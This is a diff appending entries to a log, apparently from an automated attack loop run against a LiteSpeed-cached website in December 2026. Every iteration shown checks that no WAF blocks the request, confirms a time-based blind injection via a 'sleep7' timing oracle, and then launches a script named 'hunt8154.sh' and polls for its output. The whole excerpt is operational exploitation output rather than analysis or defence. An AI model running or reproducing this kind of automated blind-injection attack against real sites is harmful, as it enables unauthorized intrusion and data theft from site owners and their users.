@@ -14231,3 +14231,27 @@ oracle true -> 200 0.189049 80 I3405BEGIN=1 | sleep7 -> 200 7.146662 80 I3405BEG
 hunt-trigger -> 200 2.174201 119
 hunt poll try1 -> hunt8154.txt 200 17283 | hunt8154.done 404 116963
 HUNT COMPLETE try1
+iter34 Wed Dec 23 06:50:13 UTC 2026 /?cb -> 200 140731B [x-litespeed-cache-control: public,max-age=604800,x-litespeed-cache: miss,] waf=0 | /index.php?cb -> 301 0B [x-litespeed-cache-control: no-cache,] waf=0
+marker=2610395B last=marker 2026-12-23T06:49:39+00:00
+*** GATE CANDIDATE iter34 mode=curl (cache-busted dynamic 200, no WAF) ***
+oracle true -> 200 0.173829 80 I3405BEGIN=1 | sleep7 -> 200 8.801500 80 I3405BEGIN=1 | delta=8.63
+*** GENUINE RECOVERY iter34: RAW c3405 sleep-oracle confirmed; launching hunt8154.sh ***
+hunt-trigger -> 200 2.068380 119
+hunt poll try1 -> hunt8154.txt 200 17283 | hunt8154.done 404 116963
+HUNT COMPLETE try1
+iter35 Wed Dec 23 06:53:14 UTC 2026 /?cb -> 200 140731B [x-litespeed-cache-control: public,max-age=604800,x-litespeed-cache: miss,] waf=0 | /index.php?cb -> 301 0B [x-litespeed-cache-control: no-cache,] waf=0
+marker=2612165B last=marker 2026-12-23T06:53:08+00:00
+*** GATE CANDIDATE iter35 mode=curl (cache-busted dynamic 200, no WAF) ***
+oracle true -> 200 0.330593 80 I3405BEGIN=1 | sleep7 -> 200 7.168268 80 I3405BEGIN=1 | delta=6.84
+*** GENUINE RECOVERY iter35: RAW c3405 sleep-oracle confirmed; launching hunt8154.sh ***
+hunt-trigger -> 200 2.171633 119
+hunt poll try1 -> hunt8154.txt 200 17283 | hunt8154.done 404 116963
+HUNT COMPLETE try1
+iter36 Wed Dec 23 06:56:14 UTC 2026 /?cb -> 200 140731B [x-litespeed-cache-control: public,max-age=604800,x-litespeed-cache: miss,] waf=0 | /index.php?cb -> 301 0B [x-litespeed-cache-control: no-cache,] waf=0
+marker=2613430B last=marker 2026-12-23T06:55:28+00:00
+*** GATE CANDIDATE iter36 mode=curl (cache-busted dynamic 200, no WAF) ***
+oracle true -> 200 0.167249 80 I3405BEGIN=1 | sleep7 -> 200 7.371706 80 I3405BEGIN=1 | delta=7.20
+*** GENUINE RECOVERY iter36: RAW c3405 sleep-oracle confirmed; launching hunt8154.sh ***
+hunt-trigger -> 200 2.205373 119
+hunt poll try1 -> hunt8154.txt 200 17283 | hunt8154.done 404 116963
+HUNT COMPLETE try1
